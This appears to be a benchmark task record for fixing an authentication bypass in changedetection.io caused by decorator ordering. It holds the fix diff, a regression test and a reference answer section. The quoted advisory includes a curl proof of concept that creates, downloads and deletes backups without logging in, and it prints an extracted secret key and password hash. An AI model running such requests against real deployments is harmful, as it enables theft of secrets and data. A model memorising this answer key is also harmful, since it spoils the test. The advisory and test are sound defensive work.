@@ -1,0 +1,292 @@
+{
+  "id": "GHSA-jmrh-xmgh-x9j4",
+  "aliases": [
+    "CVE-2026-35490",
+    "PYSEC-2026-28"
+  ],
+  "cwes": [
+    "CWE-863"
+  ],
+  "severity": "CRITICAL",
+  "package": "changedetection-io",
+  "repo": {
+    "owner": "dgtlmoon",
+    "name": "changedetection.io",
+    "url": "https://github.com/dgtlmoon/changedetection.io"
+  },
+  "base_commit": "43bba5a1b688cafa4ba591d0fb749d96f668067f",
+  "fix_commit": "31a760c2147e3e73a403baf6d7de34dc50429c85",
+  "python_requires": ">= 3.10",
+  "changed_source_files": [
+    "changedetectionio/blueprint/backups/__init__.py",
+    "changedetectionio/blueprint/backups/restore.py",
+    "changedetectionio/blueprint/browser_steps/__init__.py"
+  ],
+  "changed_test_files": [
+    "changedetectionio/tests/unit/test_auth_decorator_order.py"
+  ],
+  "source_patch": "diff --git a/changedetectionio/blueprint/backups/__init__.py b/changedetectionio/blueprint/backups/__init__.py\nindex d7600cd..a3ac3b9 100644\n--- a/changedetectionio/blueprint/backups/__init__.py\n+++ b/changedetectionio/blueprint/backups/__init__.py\n@@ -98,8 +98,8 @@ def construct_blueprint(datastore: ChangeDetectionStore):\n     backups_blueprint.register_blueprint(construct_restore_blueprint(datastore))\n     backup_threads = []\n \n-    @login_optionally_required\n     @backups_blueprint.route(\"/request-backup\", methods=['GET'])\n+    @login_optionally_required\n     def request_backup():\n         if any(thread.is_alive() for thread in backup_threads):\n             flash(gettext(\"A backup is already running, check back in a few minutes\"), \"error\")\n@@ -141,8 +141,8 @@ def construct_blueprint(datastore: ChangeDetectionStore):\n \n         return backup_info\n \n-    @login_optionally_required\n     @backups_blueprint.route(\"/download/<string:filename>\", methods=['GET'])\n+    @login_optionally_required\n     def download_backup(filename):\n         import re\n         filename = filename.strip()\n@@ -165,9 +165,9 @@ def construct_blueprint(datastore: ChangeDetectionStore):\n         logger.debug(f\"Backup download request for '{full_path}'\")\n         return send_from_directory(os.path.abspath(datastore.datastore_path), filename, as_attachment=True)\n \n-    @login_optionally_required\n     @backups_blueprint.route(\"/\", methods=['GET'])\n     @backups_blueprint.route(\"/create\", methods=['GET'])\n+    @login_optionally_required\n     def create():\n         backups = find_backups()\n         output = render_template(\"backup_create.html\",\n@@ -176,8 +176,8 @@ def construct_blueprint(datastore: ChangeDetectionStore):\n                                  )\n         return output\n \n-    @login_optionally_required\n     @backups_blueprint.route(\"/remove-backups\", methods=['GET'])\n+    @login_optionally_required\n     def remove_backups():\n \n         backup_filepath = os.path.join(datastore.datastore_path, BACKUP_FILENAME_FORMAT.format(\"*\"))\ndiff --git a/changedetectionio/blueprint/backups/restore.py b/changedetectionio/blueprint/backups/restore.py\nindex 425be47..a0b2360 100644\n--- a/changedetectionio/blueprint/backups/restore.py\n+++ b/changedetectionio/blueprint/backups/restore.py\n@@ -174,8 +174,8 @@ def construct_restore_blueprint(datastore):\n     restore_blueprint = Blueprint('restore', __name__, template_folder=\"templates\")\n     restore_threads = []\n \n-    @login_optionally_required\n     @restore_blueprint.route(\"/restore\", methods=['GET'])\n+    @login_optionally_required\n     def restore():\n         form = RestoreForm()\n         return render_template(\"backup_restore.html\",\n@@ -184,8 +184,8 @@ def construct_restore_blueprint(datastore):\n                                max_upload_mb=_MAX_UPLOAD_BYTES // (1024 * 1024),\n                                max_decompressed_mb=_MAX_DECOMPRESSED_BYTES // (1024 * 1024))\n \n-    @login_optionally_required\n     @restore_blueprint.route(\"/restore/start\", methods=['POST'])\n+    @login_optionally_required\n     def backups_restore_start():\n         if any(t.is_alive() for t in restore_threads):\n             flash(gettext(\"A restore is already running, check back in a few minutes\"), \"error\")\ndiff --git a/changedetectionio/blueprint/browser_steps/__init__.py b/changedetectionio/blueprint/browser_steps/__init__.py\nindex 92289ec..8666b34 100644\n--- a/changedetectionio/blueprint/browser_steps/__init__.py\n+++ b/changedetectionio/blueprint/browser_steps/__init__.py\n@@ -268,8 +268,8 @@ def construct_blueprint(datastore: ChangeDetectionStore):\n         return browsersteps_start_session\n \n \n-    @login_optionally_required\n     @browser_steps_blueprint.route(\"/browsersteps_start_session\", methods=['GET'])\n+    @login_optionally_required\n     def browsersteps_start_session():\n         # A new session was requested, return sessionID\n         import uuid\n@@ -304,8 +304,8 @@ def construct_blueprint(datastore: ChangeDetectionStore):\n         logger.debug(\"Starting connection with playwright - done\")\n         return {'browsersteps_session_id': browsersteps_session_id}\n \n-    @login_optionally_required\n     @browser_steps_blueprint.route(\"/browsersteps_image\", methods=['GET'])\n+    @login_optionally_required\n     def browser_steps_fetch_screenshot_image():\n         from flask import (\n             make_response,\n@@ -330,8 +330,8 @@ def construct_blueprint(datastore: ChangeDetectionStore):\n             return make_response('Unable to fetch image, is the URL correct? does the watch exist? does the step_type-n.jpeg exist?', 401)\n \n     # A request for an action was received\n-    @login_optionally_required\n     @browser_steps_blueprint.route(\"/browsersteps_update\", methods=['POST'])\n+    @login_optionally_required\n     def browsersteps_ui_update():\n         import base64\n \n",
+  "test_patch": "diff --git a/changedetectionio/tests/unit/test_auth_decorator_order.py b/changedetectionio/tests/unit/test_auth_decorator_order.py\nnew file mode 100644\nindex 0000000..ff80317\n--- /dev/null\n+++ b/changedetectionio/tests/unit/test_auth_decorator_order.py\n@@ -0,0 +1,85 @@\n+\"\"\"\n+Static analysis test: verify @login_optionally_required is always applied\n+AFTER (inner to) @blueprint.route(), not before it.\n+\n+In Flask, @route() must be the outermost decorator because it registers\n+whatever function it receives. If @login_optionally_required is placed\n+above @route(), the raw unprotected function gets registered and auth is\n+silently bypassed (GHSA-jmrh-xmgh-x9j4).\n+\n+Correct order (route outermost, auth inner):\n+    @blueprint.route('/path')\n+    @login_optionally_required\n+    def view(): ...\n+\n+Wrong order (auth never called):\n+    @login_optionally_required   ← registered by route, then discarded\n+    @blueprint.route('/path')\n+    def view(): ...\n+\"\"\"\n+\n+import ast\n+import pathlib\n+import pytest\n+\n+REPO_ROOT = pathlib.Path(__file__).parents[3]  # …/changedetection.io/\n+SOURCE_ROOT = REPO_ROOT / \"changedetectionio\"\n+\n+\n+def _is_route_decorator(node: ast.expr) -> bool:\n+    \"\"\"Return True if the decorator looks like @something.route(...).\"\"\"\n+    return (\n+        isinstance(node, ast.Call)\n+        and isinstance(node.func, ast.Attribute)\n+        and node.func.attr == \"route\"\n+    )\n+\n+\n+def _is_auth_decorator(node: ast.expr) -> bool:\n+    \"\"\"Return True if the decorator is @login_optionally_required.\"\"\"\n+    return isinstance(node, ast.Name) and node.id == \"login_optionally_required\"\n+\n+\n+def collect_violations() -> list[str]:\n+    violations = []\n+\n+    for path in SOURCE_ROOT.rglob(\"*.py\"):\n+        try:\n+            tree = ast.parse(path.read_text(encoding=\"utf-8\"), filename=str(path))\n+        except SyntaxError:\n+            continue\n+\n+        for node in ast.walk(tree):\n+            if not isinstance(node, (ast.FunctionDef, ast.AsyncFunctionDef)):\n+                continue\n+\n+            decorators = node.decorator_list\n+            auth_indices = [i for i, d in enumerate(decorators) if _is_auth_decorator(d)]\n+            route_indices = [i for i, d in enumerate(decorators) if _is_route_decorator(d)]\n+\n+            # Bad order: auth decorator appears at a lower index (higher up) than a route decorator\n+            for auth_idx in auth_indices:\n+                for route_idx in route_indices:\n+                    if auth_idx < route_idx:\n+                        rel = path.relative_to(REPO_ROOT)\n+                        violations.append(\n+                            f\"{rel}:{node.lineno} — `{node.name}`: \"\n+                            f\"@login_optionally_required (line {decorators[auth_idx].lineno}) \"\n+                            f\"is above @route (line {decorators[route_idx].lineno}); \"\n+                            f\"auth wrapper will never be called\"\n+                        )\n+\n+    return violations\n+\n+\n+def test_auth_decorator_order():\n+    violations = collect_violations()\n+    if violations:\n+        msg = (\n+            \"\\n\\nFound routes where @login_optionally_required is placed ABOVE @blueprint.route().\\n\"\n+            \"This silently disables authentication — @route() registers the raw function\\n\"\n+            \"and the auth wrapper is never called.\\n\\n\"\n+            \"Fix: move @blueprint.route() to be the outermost (topmost) decorator.\\n\\n\"\n+            + \"\\n\".join(f\"  • {v}\" for v in violations)\n+        )\n+        pytest.fail(msg)\n",
+  "summary": "changedetection.io Vulnerable to Authentication Bypass via Decorator Ordering",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `changedetection-io` has a security vulnerability (CWE-863). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "tests.unit.test_auth_decorator_order::test_auth_decorator_order"
+  ],
+  "p2p_tests": [],
+  "test_files": [
+    "changedetectionio/tests/unit/test_auth_decorator_order.py"
+  ],
+  "python": "3.10",
+  "n_before_pass": 0,
+  "n_after_pass": 1,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "aenum==2.2.6",
+    "aniso8601==10.0.1",
+    "annotated-types==0.8.0",
+    "appdirs==1.4.4",
+    "apprise==1.9.8",
+    "arrow==1.4.0",
+    "attrs==26.1.0",
+    "babel==2.18.0",
+    "backports.asyncio.runner==1.2.0",
+    "backports.zstd==1.8.0",
+    "beautifulsoup4==4.14.3",
+    "bidict==0.23.1",
+    "blinker==1.9.0",
+    "brotli==1.2.1",
+    "certifi==2026.10.23",
+    "cffi==2.1.1",
+    "cfgv==3.5.0",
+    "chardet==7.7.0",
+    "charset-normalizer==3.5.2",
+    "click==8.5.1",
+    "cryptography==44.0.0",
+    "diff-match-patch==20241021",
+    "distlib==0.4.4",
+    "elementpath==5.1.1",
+    "et_xmlfile==2.0.0",
+    "exceptiongroup==1.3.1",
+    "execnet==2.1.2",
+    "extruct==0.18.0",
+    "feedgen==1.0.0",
+    "feedparser==6.0.14",
+    "feedparser-sgmllib==2.1.0",
+    "filelock==4.1.0",
+    "Flask==3.1.3",
+    "flask-babel==4.0.0",
+    "Flask-Compress==1.26",
+    "flask-cors==6.0.5",
+    "Flask-Login==0.6.3",
+    "flask-paginate==2026.10.22",
+    "Flask-RESTful==0.3.10",
+    "Flask-SocketIO==5.7.2",
+    "Flask-WTF==1.3.0",
+    "freezegun==1.5.5",
+    "gevent==26.9.0",
+    "greenlet==3.5.6",
+    "h11==0.16.0",
+    "html-text==0.7.1",
+    "html5lib==1.1",
+    "identify==2.6.20",
+    "idna==3.20",
+    "iniconfig==2.3.1",
+    "inscriptis==2.7.5",
+    "isodate==0.7.2",
+    "itsdangerous==2.2.0",
+    "Jinja2==3.1.6",
+    "jq==1.13.0",
+    "jsonpath-ng==1.8.0",
+    "jsonschema==4.26.0",
+    "jsonschema-path==0.4.6",
+    "jsonschema-specifications==2025.9.1",
+    "jstyleson==0.0.2",
+    "lazy-object-proxy==1.12.0",
+    "Levenshtein==0.27.4",
+    "linkify-it-py==2.2.0",
+    "loguru==0.8.0",
+    "lxml==6.1.3",
+    "lxml_html_clean==0.4.6",
+    "Markdown==3.10.3",
+    "MarkupSafe==3.0.4",
+    "mf2py==2.0.2",
+    "mock==5.2.0",
+    "more-itertools==11.1.0",
+    "mypy_extensions==1.2.0",
+    "nodeenv==1.12.0",
+    "nose==1.3.7",
+    "oauthlib==4.0.1",
+    "openapi-core==0.23.1",
+    "openapi-schema-validator==0.8.1",
+    "openapi-spec-validator==0.8.5",
+    "openpyxl==3.1.5",
+    "ordered-set==4.1.0",
+    "orjson==3.13.0",
+    "outcome==1.3.0.post0",
+    "packaging==26.3",
+    "paho-mqtt==2.2.0",
+    "panzi-json-logic==1.0.1",
+    "pathable==0.5.0",
+    "pillow==12.3.0",
+    "pip==23.0.1",
+    "platformdirs==4.12.4",
+    "pluggy==1.7.0",
+    "pre_commit==4.6.2",
+    "price-parser==0.5.1",
+    "psutil==7.2.2",
+    "puremagic==1.30",
+    "pycparser==3.11",
+    "pydantic==2.14.3",
+    "pydantic-settings==2.15.0",
+    "pydantic_core==2.50.4",
+    "pyee==13.0.1",
+    "Pygments==2.21.0",
+    "pyparsing==3.3.3",
+    "pyppeteer-ng==2.0.0rc13",
+    "pyppeteerstealth==0.0.5",
+    "pyrdfa3==3.6.5",
+    "PySocks==1.7.1",
+    "pytest==9.2.0",
+    "pytest-asyncio==1.5.0",
+    "pytest-flask==1.3.0",
+    "pytest-mock==3.17.0",
+    "pytest-xdist==3.8.0",
+    "python-dateutil==3.0.0",
+    "python-discovery==1.9.5",
+    "python-dotenv==1.2.4",
+    "python-engineio==4.15.1",
+    "python-socketio==5.18.1",
+    "pytz==2026.6",
+    "PyYAML==6.0.3",
+    "RapidFuzz==3.14.5",
+    "rdflib==7.6.0",
+    "referencing==0.37.0",
+    "requests==2.34.2",
+    "requests-file==3.0.1",
+    "requests-mock==1.12.1",
+    "requests-oauthlib==2.0.0",
+    "responses==0.26.3",
+    "rfc3339-validator==0.1.4",
+    "rpds-py==0.30.0",
+    "ruff==0.17.5",
+    "selenium==4.31.0",
+    "setuptools==79.0.1",
+    "simple-websocket==1.1.0",
+    "six==1.17.0",
+    "sniffio==1.3.1",
+    "sortedcontainers==2.4.0",
+    "soupsieve==2.10",
+    "timeago==1.0.16",
+    "tomli==2.5.0",
+    "tqdm==4.70.1",
+    "trio==0.35.0",
+    "trio-websocket==0.12.2",
+    "typing-inspect==0.5.0",
+    "typing-inspection==0.4.5",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==1.26.20",
+    "validators==0.35.0",
+    "virtualenv==21.15.6",
+    "w3lib==2.5.0",
+    "webencodings==0.6.1",
+    "websocket-client==1.9.2",
+    "websockets==10.4",
+    "Werkzeug==3.1.6",
+    "wheel==0.46.3",
+    "wsproto==1.3.2",
+    "WTForms==3.2.2",
+    "zope.event==6.2",
+    "zope.interface==8.6"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "GHSA-jmrh-xmgh-x9j4",
+      "summary": "changedetection.io Vulnerable to Authentication Bypass via Decorator Ordering",
+      "details": "### Summary\n\nOn 13 routes across 5 blueprint files, the `@login_optionally_required` decorator is placed **before** (outer to) `@blueprint.route()` instead of after it. In Flask, `@route()` must be the outermost decorator because it registers the function it receives. When the order is reversed, `@route()` registers the **original undecorated function**, and the auth wrapper is never in the call chain. This silently disables authentication on these routes.\n\nThe developer correctly uses the decorator on 30+ other routes with the proper order, making this a classic consistency gap.\n\n### Details\n\n**Correct order (used on 30+ routes):**\n```python\n@blueprint.route('/settings', methods=['GET'])\n@login_optionally_required\ndef settings():\n    ...\n```\n\n**Incorrect order (13 vulnerable routes):**\n```python\n@login_optionally_required          # ← Applied to return value of @route, NOT the view\n@blueprint.route('/backups/download/<filename>')  # ← Registers raw function\ndef download_backup(filename):\n    ...\n```\n\n## POC\n```\n=== PHASE 1: Confirm Authentication is Required ===\n\n$ curl -s -o /dev/null -w \"%{http_code}\" http://127.0.0.1:5557/\nMain page:     HTTP 302 -> http://127.0.0.1:5557/login?next=/\n$ curl -s -o /dev/null -w \"%{http_code}\" http://127.0.0.1:5557/settings\nSettings page: HTTP 302 (auth required, redirects to login)\n\nPassword is set. Unauthenticated requests to / and /settings\nare properly redirected to /login.\n\n=== PHASE 2: Authentication Bypass on Backup Routes ===\n(All requests made WITHOUT any session cookie)\n\n--- Exploit 1: Trigger backup creation ---\n$ curl -s -o /dev/null -w \"%{http_code}\" http://127.0.0.1:5557/backups/request-backup\nResponse: HTTP 302 -> http://127.0.0.1:5557/backups/\n(302 redirects to /backups/ listing page, NOT to /login -- backup was created)\n\n--- Exploit 2: List backups page ---\n$ curl -s -o /dev/null -w \"%{http_code}\" http://127.0.0.1:5557/backups/\nResponse: HTTP 200\n\n--- Exploit 3: Extract backup filenames ---\n$ curl -s http://127.0.0.1:5557/backups/ | grep changedetection-backup\nFound: changedetection-backup-20260331005425.zip\n\n--- Exploit 4: Download backup without authentication ---\n$ curl -s -o /tmp/stolen_backup.zip http://127.0.0.1:5557/backups/download/changedetection-backup-20260331005425.zip\nResponse: HTTP 200\n\n$ file /tmp/stolen_backup.zip\n/tmp/stolen_backup.zip: Zip archive data, at least v2.0 to extract, compression method=deflate\n\n$ ls -la /tmp/stolen_backup.zip\n-rw-r--r-- 1 root root 92559 Mar 31 00:54 /tmp/stolen_backup.zip\n\n$ unzip -l /tmp/stolen_backup.zip\nArchive:  /tmp/stolen_backup.zip\n  Length      Date    Time    Name\n---------  ---------- -----   ----\n    26496  2026-03-31 00:54   url-watches.json\n       64  2026-03-31 00:52   secret.txt\n       51  2026-03-31 00:52   4ff247a9-0d8e-4308-8569-f6137fa76e0d/history.txt\n     1682  2026-03-31 00:52   4ff247a9-0d8e-4308-8569-f6137fa76e0d/4b7f61d9f981b92103a6659f0d79a93e.txt.br\n     4395  2026-03-31 00:52   4ff247a9-0d8e-4308-8569-f6137fa76e0d/1774911131.html.br\n    40877  2026-03-31 00:52   c8d85001-19d1-47a1-a8dc-f45876789215/6b3a3023b357a0ea25fc373c7e358ce2.txt.br\n       51  2026-03-31 00:52   c8d85001-19d1-47a1-a8dc-f45876789215/history.txt\n    40877  2026-03-31 00:52   c8d85001-19d1-47a1-a8dc-f45876789215/1774911131.html.br\n       73  2026-03-31 00:54   url-list.txt\n      155  2026-03-31 00:54   url-list-with-tags.txt\n---------                     -------\n   114721                     10 files\n\n--- Exploit 5: Extract sensitive data from backup ---\nApplication password hash: pG+Bq6s4/EhsRqYZYc7kiGEG1QMd2hMuadD5qCMbSBcRIMnGTATliX/P0vFX...\nWatched URLs:\n  - https://news.ycombinator.com/  (UUID: 4ff247a9...)\n  - https://changedetection.io/CHANGELOG.txt  (UUID: c8d85001...)\n\nFlask secret key: 7cb14f56dc4f26761a22e7d35cc7b6911bfaa5e0790d2b58dadba9e529e5a4d6\n\n--- Exploit 6: Delete all backups without auth ---\n$ curl -s -o /dev/null -w \"%{http_code}\" http://127.0.0.1:5557/backups/remove-backups\nResponse: HTTP 302\n\n=== PHASE 3: Cross-Verification ===\n\nVerify protected routes still require auth:\n  /         -> HTTP 302 (302 = protected)\n  /settings -> HTTP 302 (302 = protected)\n\n=== RESULTS ===\n\nPROTECTED routes (auth required, HTTP 302 -> /login):\n  /              HTTP 302\n  /settings      HTTP 302\n\nBYPASSED routes (no auth needed):\n  /backups/request-backup  HTTP 302 (triggers backup creation, redirects to /backups/ not /login)\n  /backups/                HTTP 200 (lists all backups)\n  /backups/download/<file> HTTP 200 (downloads backup with secrets)\n  /backups/remove-backups  HTTP 302 (deletes all backups)\n\n[+] CONFIRMED: Authentication bypass on backup routes!\n```\n\n### Impact\n\n- **Complete data exfiltration** — Backups contain all monitored URLs, notification webhook URLs (which may contain API tokens for Slack, Discord, etc.), and configuration\n- **Backup restore = config injection** — Attacker can upload a malicious backup with crafted watch configs\n- **SSRF** — Proxy check endpoint can be triggered to scan internal network\n- **Browser session hijacking** — Browser steps endpoints allow controlling Playwright sessions\n\n### Remediation\n\nSwap the decorator order on all 13 routes. `@blueprint.route()` must be outermost:\n\n```python\n# Before (VULNERABLE):\n@login_optionally_required\n@blueprint.route('/backups/download/<filename>')\ndef download_backup(filename):\n\n# After (FIXED):\n@blueprint.route('/backups/download/<filename>')\n@login_optionally_required\ndef download_backup(filename):\n```",
+      "aliases": [
+        "CVE-2026-35490",
+        "PYSEC-2026-28"
+      ],
+      "published": "2026-04-06T18:00:01Z",
+      "modified": "2026-06-05T14:30:12.652829317Z",
+      "severity": "CRITICAL",
+      "cwe_ids": [
+        "CWE-863"
+      ],
+      "affected": [
+        {
+          "package": "changedetection-io",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "0.54.8"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/dgtlmoon/changedetection.io/security/advisories/GHSA-jmrh-xmgh-x9j4"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-35490"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/dgtlmoon/changedetection.io/commit/31a760c2147e3e73a403baf6d7de34dc50429c85"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/dgtlmoon/changedetection.io"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/dgtlmoon/changedetection.io/releases/tag/0.54.8"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/pypa/advisory-database/tree/main/vulns/changedetection-io/PYSEC-2026-28.yaml"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/GHSA-jmrh-xmgh-x9j4",
+      "related_advisories": [
+        {
+          "id": "PYSEC-2026-28",
+          "summary": "",
+          "details": "changedetection.io is a free open source web page change detection tool. Prior to 0.54.8, the @login_optionally_required decorator is placed before (outer to) @blueprint.route() instead of after it. In Flask, @route() must be the outermost decorator because it registers the function it receives. When the order is reversed, @route() registers the original undecorated function, and the auth wrapper is never in the call chain. This silently disables authentication on these routes. This vulnerability is fixed in 0.54.8.",
+          "source": "https://api.osv.dev/v1/vulns/PYSEC-2026-28"
+        }
+      ],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "31a760c2147e3e73a403baf6d7de34dc50429c85",
+      "authored_at": "2026-04-04T05:57:35+02:00",
+      "committed_at": "2026-04-04T05:58:53+02:00",
+      "message": "CVE-2026-35490 - Authentication Bypass via Decorator Ordering",
+      "url": "https://github.com/dgtlmoon/changedetection.io/commit/31a760c2147e3e73a403baf6d7de34dc50429c85"
+    },
+    "pull_requests": [],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-13T19:50:49+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
